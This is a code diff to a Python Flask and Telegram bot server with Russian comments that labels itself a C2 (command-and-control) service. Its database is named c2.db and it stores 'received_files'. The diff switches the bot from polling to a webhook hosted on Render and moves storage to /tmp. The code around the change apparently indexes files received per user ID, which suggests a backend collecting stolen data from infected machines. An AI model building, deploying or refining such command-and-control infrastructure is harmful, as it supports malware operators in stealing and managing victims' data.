@@ -2,7 +2,6 @@ import os
 import json
 import logging
 import sqlite3
-import threading
 from datetime import datetime, timezone
 
 import telebot
@@ -11,9 +10,11 @@ from flask import Flask, request, jsonify
 # --- СЕКРЕТЫ ИЗ ENV ---
 BOT_TOKEN = os.environ.get("BOT_TOKEN", "")
 ADMIN_ID = int(os.environ.get("ADMIN_ID", "0"))
-DB_PATH = os.environ.get("DB_PATH", "/data/c2.db")
-UPLOAD_DIR = os.environ.get("UPLOAD_DIR", "/data/received_files")
+DB_PATH = os.environ.get("DB_PATH", "/tmp/c2.db")
+UPLOAD_DIR = os.environ.get("UPLOAD_DIR", "/tmp/received_files")
 PORT = int(os.environ.get("PORT", 10000))
+# URL сервиса на Render (для webhook)
+RENDER_URL = os.environ.get("RENDER_EXTERNAL_URL", "https://dfdsfsdfs.onrender.com")
 
 logging.basicConfig(
     level=logging.INFO,
@@ -234,20 +235,31 @@ def search(message):
     bot.reply_to(message, "🔍 <b>Результаты:</b>\n" +
                  "\n".join(f"{r['user_id']}: [{r['type']}] {r['name']}" for r in rows))
 
-def run_bot():
-    if not bot:
-        log.error("BOT_TOKEN не задан — бот не запущен.")
-        return
-    log.info("bot polling start")
-    while True:
-        try:
-            bot.infinity_polling(timeout=60, long_polling_timeout=30)
-        except Exception as e:
-            log.exception("polling died: %s — restart in 5s", e)
-            import time
-            time.sleep(5)
+# --- WEBHOOK ---
+@app.route(f"/webhook/{BOT_TOKEN}", methods=["POST"])
+def webhook():
+    if request.headers.get("content-type") == "application/json":
+        json_string = request.get_data().decode("utf-8")
+        update = telebot.types.Update.de_json(json_string)
+        bot.process_new_updates([update])
+        return "", 200
+    return "", 403
+
+@app.route("/", methods=["GET"])
+def index():
+    return "C2 is running", 200
 
 if __name__ == "__main__":
-    threading.Thread(target=run_bot, daemon=True).start()
+    # Устанавливаем webhook при старте
+    if bot and BOT_TOKEN:
+        try:
+            bot.remove_webhook()
+            webhook_url = f"{RENDER_URL}/webhook/{BOT_TOKEN}"
+            log.info(f"Setting webhook to: {webhook_url}")
+            bot.set_webhook(url=webhook_url)
+            log.info("Webhook set successfully.")
+        except Exception as e:
+            log.error(f"Failed to set webhook: {e}")
+    
     log.info("flask listen on 0.0.0.0:%d", PORT)
     app.run(host="0.0.0.0", port=PORT, threaded=True)
